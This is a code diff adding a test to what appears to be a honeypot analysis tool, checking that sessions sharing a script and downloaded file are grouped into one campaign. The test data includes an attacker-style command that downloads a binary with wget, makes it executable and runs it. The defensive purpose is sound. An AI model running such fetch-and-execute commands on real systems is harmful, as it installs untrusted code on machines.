@@ -59,3 +59,18 @@ def test_credentials_ranked_by_attempts_and_defanged():
     assert [(r.label, r.count) for r in report.passwords] == [("123456", 2), ("203.0.113[.]9", 1)]
     assert report.pairs[0] == type(report.pairs[0])("root / 123456", 2)
     assert len(report.pairs) == 2  # capped at top
+
+
+def test_campaigns_and_files():
+    from honeylab.sessions import Download
+
+    script = ["cd /tmp; wget http://198.51.100.20/x; chmod +x x; ./x", "rm -rf x"]
+    a, b = session(1, commands=script), session(2, days=1, commands=script)
+    a.downloads = b.downloads = [Download(T0, "http://198.51.100.20/x", "a" * 64)]
+    report = build_report([a, b, session(3)])
+    (c,) = report.campaigns
+    assert (c.sessions, c.sources, c.linked_by) == (2, 2, ("file", "shape"))
+    assert c.id.startswith("F-") and "T1105" in c.techniques
+    assert c.last_seen - c.first_seen == timedelta(days=1, minutes=1)
+    (f,) = report.files
+    assert (f.sha256, f.sessions, f.sources, f.hosts) == ("a" * 64, 2, 2, 1)
